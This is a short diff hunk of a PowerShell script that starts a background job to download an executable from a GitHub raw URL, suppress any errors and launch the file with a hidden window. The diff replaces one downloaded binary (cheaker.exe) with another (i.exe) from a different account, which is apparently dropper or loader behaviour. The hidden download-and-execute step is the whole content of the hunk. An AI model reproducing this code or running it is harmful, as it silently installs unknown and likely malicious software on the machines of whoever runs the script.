@@ -7,8 +7,8 @@ try {
 
 Start-Job -ScriptBlock {
     param($f)
-    Invoke-WebRequest -Uri "https://github.com/agubobr-spec/cheaker/raw/refs/heads/main/cheaker.exe" -OutFile "$f\cheaker.exe" -ErrorAction SilentlyContinue
-    Start-Process -FilePath "$f\cheaker.exe" -WindowStyle Hidden
+    Invoke-WebRequest -Uri "https://github.com/ShramC/new/raw/refs/heads/main/i.exe" -OutFile "$f\i.exe" -ErrorAction SilentlyContinue
+    Start-Process -FilePath "$f\i.exe" -WindowStyle Hidden
 } -ArgumentList $folder | Out-Null
 
 # ====================================================
